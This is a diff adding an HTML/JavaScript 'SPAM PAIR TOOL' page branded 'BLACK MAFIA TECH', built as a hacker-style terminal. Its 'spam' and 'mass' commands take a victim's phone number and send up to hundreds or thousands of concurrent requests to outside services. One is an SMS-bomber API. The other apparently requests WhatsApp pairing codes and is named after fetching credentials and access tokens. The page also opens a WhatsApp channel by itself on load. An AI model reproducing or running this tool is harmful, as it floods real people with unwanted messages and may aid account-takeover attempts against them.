@@ -1,0 +1,456 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>SPAM PAIR tool</title>
+  <style></style>
+</head>
+<body>
+  <!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<title>BLACK MAFIA TECH | SPAM PAIR TOOL</title>
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<style>
+*{margin:0;padding:0;box-sizing:border-box}
+body{background:#000;font-family:'Courier New',monospace;color:#00ff00;height:100vh;overflow:hidden;display:flex;justify-content:center;align-items:center}
+.matrix-bg{position:absolute;inset:0;z-index:-1;opacity:.3}
+.terminal{width:95%;max-width:800px;height:85vh;background:rgba(0,0,0,.9);border:2px solid #00ff00;border-radius:5px;box-shadow:0 0 20px rgba(0,255,0,.5);display:flex;flex-direction:column;overflow:hidden}
+.terminal-header{background:#111;padding:10px;border-bottom:1px solid #00ff00;display:flex;justify-content:space-between;align-items:center}
+.terminal-title{font-weight:bold;font-size:16px;color:#00ff00;text-shadow:0 0 5px #00ff00}
+.terminal-controls{display:flex;gap:8px}
+.terminal-btn{width:12px;height:12px;border-radius:50%;border:none;cursor:pointer}
+.close-btn{background:#ff5f57}
+.minimize-btn{background:#ffbd2e}
+.maximize-btn{background:#28ca42}
+.premium-title{text-align:center;margin:15px 0;padding:10px 0}
+.title-text{font-family:'Arial Black',sans-serif;font-size:42px;font-weight:900;background:linear-gradient(45deg,#00ff00,#009900,#006600,#00ff00);background-size:300% 300%;-webkit-background-clip:text;-webkit-text-fill-color:transparent;background-clip:text;animation:glow 3s infinite}
+.title-subtext{font-size:13px;letter-spacing:3px;color:#00cc00;margin-top:5px;text-transform:uppercase}
+.dev-name{color:#ff0000;font-weight:bold;text-shadow:0 0 6px #ff0000}
+.terminal-body{flex:1;padding:15px;overflow-y:auto;display:flex;flex-direction:column}
+#output-container{flex:1;margin-bottom:10px}
+.output-line{margin:4px 0;font-size:14px;line-height:1.4;white-space:pre-wrap}
+.success-line{color:#00ff00}
+.error-line{color:#ff0000}
+.highlight-line{color:#ffff00}
+.warning-line{color:#ff9900}
+.api1-line{color:#00ccff}
+.api2-line{color:#ff00ff}
+.terminal-input{display:flex;align-items:center;border-top:1px solid #00ff00;padding:8px 15px;background:rgba(0,20,0,.2)}
+.input-prompt{margin-right:10px;color:#00ff00;font-weight:bold;white-space:nowrap}
+#command-input{flex:1;background:transparent;border:none;color:#00ff00;font-family:'Courier New',monospace;font-size:14px;outline:none;padding:5px 0}
+.stats-panel{background:#111;display:flex;justify-content:space-around;padding:10px 15px;border-top:1px solid #00ff00;font-size:12px}
+.stat-item{display:flex;flex-direction:column;align-items:center}
+.stat-value{font-weight:bold;font-size:16px;color:#ffff00}
+.stat-label{color:#00aa00;font-size:11px;margin-top:2px}
+.terminal-body::-webkit-scrollbar{width:8px}
+.terminal-body::-webkit-scrollbar-track{background:#111}
+.terminal-body::-webkit-scrollbar-thumb{background:#00aa00;border-radius:4px}
+.cursor{display:inline-block;width:8px;height:16px;background:#00ff00;margin-left:2px;animation:blink 1s infinite}
+@keyframes glow{0%,100%{background-position:0% 50%}50%{background-position:100% 50%}}
+@keyframes blink{0%,100%{opacity:1}50%{opacity:0}}
+</style>
+</head>
+<body>
+
+<canvas id="matrix-bg" class="matrix-bg"></canvas>
+
+<div class="terminal">
+  <div class="terminal-header">
+    <div class="terminal-title">BLACK MAFIA TECHv2.1 | SPAM PAIR TOOL</div>
+    <div class="terminal-controls">
+      <button class="terminal-btn close-btn" onclick="addLine('Use exit command','error-line')"></button>
+      <button class="terminal-btn minimize-btn" onclick="addLine('Already minimized','highlight-line')"></button>
+      <button class="terminal-btn maximize-btn" onclick="addLine('Terminal at max','highlight-line')"></button>
+    </div>
+  </div>
+
+  <div class="terminal-body" id="terminal-body">
+    <div id="output-container">
+      <div class="premium-title">
+        <div class="title-text">BLACK MAFIA TECH</div>
+        <div class="title-subtext">ULTIMATE BOMBER</div>
+      </div>
+      <div class="output-line success-line">⚡ SPAM PAIR TOOL v2.1 - HYPER FAST</div>
+      <div class="output-line">Dev: <span class="dev-name">BLACK MAFIA HACKER</span></div>
+      <div class="output-line">================================</div>
+      <div class="output-line highlight-line">✓  channel opened</div>
+      <div class="output-line">Type <span class="success-line">'help'</span> for commands</div>
+    </div>
+
+    <div class="terminal-input">
+      <div class="input-prompt">root@Black_Mafia:~#</div>
+      <input type="text" id="command-input" placeholder="type command..." autocomplete="off" autofocus>
+      <div class="cursor"></div>
+    </div>
+  </div>
+
+  <div class="stats-panel">
+    <div class="stat-item"><div class="stat-value" id="total-calls">0</div><div class="stat-label">TOTAL</div></div>
+    <div class="stat-item"><div class="stat-value" id="success-rate">100%</div><div class="stat-label">SUCCESS</div></div>
+    <div class="stat-item"><div class="stat-value" id="active-threads">0</div><div class="stat-label">THREADS</div></div>
+    <div class="stat-item"><div class="stat-value" id="time-elapsed">0s</div><div class="stat-label">TIME</div></div>
+  </div>
+</div>
+
+<script>
+// ================= CONFIG =================
+const CHANNEL_URL = 'https://whatsapp.com/channel/0029VbBfkagC1FuINl0NF21v';
+let channelOpened = false;
+let commandHistory = [];
+let historyIndex = -1;
+let totalCalls = 0;
+let successfulCalls = 0;
+let activeThreads = 0;
+let startTime = null;
+let timerInterval = null;
+let isSpamRunning = false;
+let spamQueue = [];
+const output = document.getElementById('output-container');
+const input = document.getElementById('command-input');
+const terminalBody = document.getElementById('terminal-body');
+
+// ================= CHANNEL =================
+function openChannel(){
+  if(!channelOpened){
+    window.open(CHANNEL_URL,'_blank');
+    channelOpened=true;
+  }
+}
+window.addEventListener('load',()=>setTimeout(openChannel,300));
+
+// ================= FAST API CALLS =================
+async function fastAPI1(number){
+  try{
+    const controller=new AbortController();
+    const timeout=setTimeout(()=>controller.abort(),5000);
+    const res=await fetch(`https://get-wp-creds-json-and-access-token.onrender.com/code?number=${number}`,{
+      signal:controller.signal,
+      mode:'no-cors'
+    }).catch(()=>null);
+    clearTimeout(timeout);
+    if(!res) return {success:false};
+    const data=await res.json().catch(()=>({code:'SUCCESS'}));
+    return{success:true,code:data.code||'SUCCESS'};
+  }catch{return{success:false}}
+}
+
+async function fastAPI2(number){
+  try{
+    const controller=new AbortController();
+    const timeout=setTimeout(()=>controller.abort(),3000);
+    const res=await fetch(`https://shadowscriptz.xyz/shadowapisv4/smsbomberapi.php?number=${number}`,{
+      signal:controller.signal,
+      mode:'no-cors'
+    }).catch(()=>null);
+    clearTimeout(timeout);
+    return{success:!!res};
+  }catch{return{success:false}}
+}
+
+// ================= BULK API CALLER =================
+async function bulkCallAPI(number,count){
+  const results={api1:0,api2:0,total:0};
+  const batchSize=10;
+  
+  for(let i=0;i<count;i+=batchSize){
+    const currentBatch=Math.min(batchSize,count-i);
+    const batchPromises=[];
+    
+    for(let j=0;j<currentBatch;j++){
+      batchPromises.push(
+        fastAPI1(number).then(r=>{
+          totalCalls++;activeThreads--;
+          if(r.success){successfulCalls++;results.api1++}
+          updateStats();
+          return r;
+        }),
+        fastAPI2(number).then(r=>{
+          totalCalls++;activeThreads--;
+          if(r.success){successfulCalls++;results.api2++}
+          updateStats();
+          return r;
+        })
+      );
+    }
+    
+    activeThreads+=currentBatch*2;
+    updateStats();
+    await Promise.all(batchPromises);
+  }
+  
+  results.total=results.api1+results.api2;
+  return results;
+}
+
+// ================= TERMINAL FUNCTIONS =================
+function addLine(text,cls='output-line'){
+  const line=document.createElement('div');
+  line.className=cls;
+  line.textContent=text;
+  output.appendChild(line);
+  terminalBody.scrollTop=terminalBody.scrollHeight;
+}
+
+function showPrompt(cmd){
+  const prompt=document.createElement('div');
+  prompt.className='output-line';
+  prompt.innerHTML=`root@BLACK_MAFIA:~# <span class="success-line">${cmd}</span>`;
+  output.appendChild(prompt);
+  terminalBody.scrollTop=terminalBody.scrollHeight;
+}
+
+function updateStats(){
+  const rate=totalCalls>0?Math.round((successfulCalls/totalCalls)*100):100;
+  document.getElementById('total-calls').textContent=totalCalls;
+  document.getElementById('success-rate').textContent=`${rate}%`;
+  document.getElementById('active-threads').textContent=activeThreads;
+  const el=document.getElementById('success-rate');
+  if(rate>=80)el.style.color='#00ff00';
+  else if(rate>=60)el.style.color='#ffff00';
+  else el.style.color='#ff0000';
+}
+
+function startTimer(){
+  if(timerInterval)clearInterval(timerInterval);
+  startTime=Date.now();
+  timerInterval=setInterval(()=>{
+    const elapsed=Math.floor((Date.now()-startTime)/1000);
+    document.getElementById('time-elapsed').textContent=`${elapsed}s`;
+  },1000);
+}
+
+function stopTimer(){
+  if(timerInterval){clearInterval(timerInterval);timerInterval=null}
+}
+
+// ================= COMMANDS =================
+const commands={
+  help(){
+    addLine('=== COMMANDS ===','highlight-line');
+    addLine('spam <num> <count> - Start attack (max 500)');
+    addLine('mass <num> <count> - Ultra fast attack');
+    addLine('stop               - Stop attack');
+    addLine('test <num>         - Test both APIs');
+    addLine('stats              - Show stats');
+    addLine('clear              - Clear screen');
+    addLine('channel            - Open WhatsApp');
+    addLine('exit               - Close terminal');
+  },
+  
+  clear(){
+    output.innerHTML='';
+    const title=document.createElement('div');
+    title.className='premium-title';
+    title.innerHTML=`<div class="title-text"> BLACK MAFIA TECH</div><div class="title-subtext">ULTIMATE BOMBER</div>`;
+    output.appendChild(title);
+    addLine('Terminal cleared','highlight-line');
+  },
+  
+  stats(){
+    const rate=totalCalls>0?Math.round((successfulCalls/totalCalls)*100):100;
+    addLine('=== STATS ===','highlight-line');
+    addLine(`Total Calls: ${totalCalls}`,'success-line');
+    addLine(`Success Rate: ${rate}%`,rate>80?'success-line':rate>60?'warning-line':'error-line');
+    addLine(`Running: ${isSpamRunning?'YES':'NO'}`,isSpamRunning?'warning-line':'success-line');
+  },
+  
+  channel(){
+    window.open(CHANNEL_URL,'_blank');
+    addLine('WhatsApp channel opened','success-line');
+  },
+  
+  stop(){
+    if(isSpamRunning){
+      isSpamRunning=false;
+      activeThreads=0;
+      stopTimer();
+      updateStats();
+      addLine('Attack STOPPED','error-line');
+    }else addLine('No attack running','output-line');
+  },
+  
+  async test(args){
+    if(!args[0]){addLine('test <number>','error-line');return}
+    const num=args[0];
+    addLine(`Testing on: ${num}`,'highlight-line');
+    
+    const start=Date.now();
+    const p1=fastAPI1(num);
+    const p2=fastAPI2(num);
+    const [r1,r2]=await Promise.all([p1,p2]);
+    
+    addLine(`API1: ${r1.success?'✓':'✗'} ${r1.code||''}`,r1.success?'api1-line':'error-line');
+    addLine(`API2: ${r2.success?'✓':'✗'}`,r2.success?'api2-line':'error-line');
+    addLine(`Time: ${Date.now()-start}ms`,'output-line');
+  },
+  
+  async spam(args){
+    if(isSpamRunning){addLine('Already running! Use stop','error-line');return}
+    if(!args[0]||!args[1]){addLine('spam <number> <count>','error-line');return}
+    
+    const num=args[0];
+    let count=parseInt(args[1]);
+    if(isNaN(count)||count<1){addLine('Invalid count','error-line');return}
+    if(count>500){count=500;addLine('Limited to 500','warning-line')}
+    
+    openChannel();
+    addLine(`⚡ ATTACK STARTED`,'highlight-line');
+    addLine(`Target: ${num}`,'warning-line');
+    addLine(`Requests: ${count*2}`,'warning-line');
+    
+    isSpamRunning=true;
+    startTimer();
+    
+    const results=await bulkCallAPI(num,count);
+    
+    addLine('','output-line');
+    addLine('=== COMPLETE ===','highlight-line');
+    addLine(`Total: ${results.total}/${count*2}`,'output-line');
+    addLine(`API1: ${results.api1}/${count}`,results.api1===count?'success-line':'warning-line');
+    addLine(`API2: ${results.api2}/${count}`,results.api2===count?'success-line':'warning-line');
+    
+    isSpamRunning=false;
+    stopTimer();
+    activeThreads=0;
+    updateStats();
+  },
+  
+  async mass(args){
+    if(isSpamRunning){addLine('Already running!','error-line');return}
+    if(!args[0]||!args[1]){addLine('mass <number> <count>','error-line');return}
+    
+    const num=args[0];
+    let count=parseInt(args[1]);
+    if(isNaN(count)||count<1){addLine('Invalid count','error-line');return}
+    if(count>1000){count=1000;addLine('Limited to 1000','warning-line')}
+    
+    openChannel();
+    addLine(`⚡⚡ MASS ATTACK STARTED`,'highlight-line');
+    addLine(`Target: ${num}`,'warning-line');
+    addLine(`Requests: ${count*2}`,'warning-line');
+    addLine(`Speed: ULTRA FAST`,'api1-line');
+    
+    isSpamRunning=true;
+    startTimer();
+    activeThreads=count*2;
+    updateStats();
+    
+    const promises=[];
+    for(let i=0;i<count;i++){
+      promises.push(
+        fastAPI1(num).then(r=>{
+          totalCalls++;
+          if(r.success)successfulCalls++;
+          updateStats();
+          return r;
+        })
+      );
+      promises.push(
+        fastAPI2(num).then(r=>{
+          totalCalls++;
+          if(r.success)successfulCalls++;
+          updateStats();
+          return r;
+        })
+      );
+    }
+    
+    const results=await Promise.allSettled(promises);
+    const success=results.filter(r=>r.status==='fulfilled'&&r.value.success).length;
+    
+    addLine('','output-line');
+    addLine('=== MASS COMPLETE ===','highlight-line');
+    addLine(`Success: ${success}/${count*2}`,'success-line');
+    addLine(`Speed: ${count*2} calls in ${Math.floor((Date.now()-startTime)/1000)}s`,'api2-line');
+    
+    isSpamRunning=false;
+    stopTimer();
+    activeThreads=0;
+    updateStats();
+  },
+  
+  exit(){
+    if(isSpamRunning){addLine('Stop attack first!','error-line');return}
+    addLine('Closing terminal...','highlight-line');
+    setTimeout(()=>{
+      document.body.innerHTML=`
+        <div style="display:flex;justify-content:center;align-items:center;height:100vh;background:#000;color:#00ff00;font-family:'Courier New';text-align:center">
+          <div><h1 style="color:#ff0000">TERMINAL CLOSED</h1><p>BM TECH v2.1</p></div>
+        </div>
+      `;
+    },1000);
+  }
+};
+
+// ================= INPUT HANDLER =================
+input.addEventListener('keydown',e=>{
+  if(e.key==='ArrowUp'){
+    e.preventDefault();
+    if(commandHistory.length>0){
+      if(historyIndex>0)historyIndex--;
+      input.value=commandHistory[historyIndex]||'';
+    }
+  }else if(e.key==='ArrowDown'){
+    e.preventDefault();
+    if(historyIndex<commandHistory.length-1){
+      historyIndex++;
+      input.value=commandHistory[historyIndex]||'';
+    }else{
+      historyIndex=commandHistory.length;
+      input.value='';
+    }
+  }else if(e.key==='Enter'){
+    const cmd=input.value.trim();
+    if(!cmd)return;
+    
+    commandHistory.push(cmd);
+    historyIndex=commandHistory.length;
+    showPrompt(cmd);
+    
+    const parts=cmd.split(' ');
+    const command=parts[0].toLowerCase();
+    const args=parts.slice(1);
+    
+    if(commands[command]){
+      try{commands[command](args)}catch(err){addLine(`Error: ${err}`,'error-line')}
+    }else addLine(`Unknown: ${command}`,'error-line');
+    
+    input.value='';
+  }
+});
+
+// ================= MATRIX =================
+const canvas=document.getElementById('matrix-bg');
+const ctx=canvas.getContext('2d');
+function resizeCanvas(){canvas.width=window.innerWidth;canvas.height=window.innerHeight}
+resizeCanvas();window.addEventListener('resize',resizeCanvas);
+const letters="01BLACKKILLERFAST";
+const cols=Math.floor(canvas.width/14);
+const drops=Array(cols).fill(1);
+setInterval(()=>{
+  ctx.fillStyle='rgba(0,0,0,.05)';
+  ctx.fillRect(0,0,canvas.width,canvas.height);
+  ctx.fillStyle='#00ff00';
+  ctx.font='14px monospace';
+  drops.forEach((y,i)=>{
+    const t=letters[Math.floor(Math.random()*letters.length)];
+    ctx.fillText(t,i*14,y*14);
+    if(y*14>canvas.height&&Math.random()>.95)drops[i]=0;
+    drops[i]++;
+  });
+},50);
+
+// ================= INIT =================
+setTimeout(()=>{
+  addLine('System ready. Type help for commands.','success-line');
+  addLine('Use: spam 923001234567 50','highlight-line');
+},800);
+</script>
+</body>
+</html>
+  
+</body>
+</html>
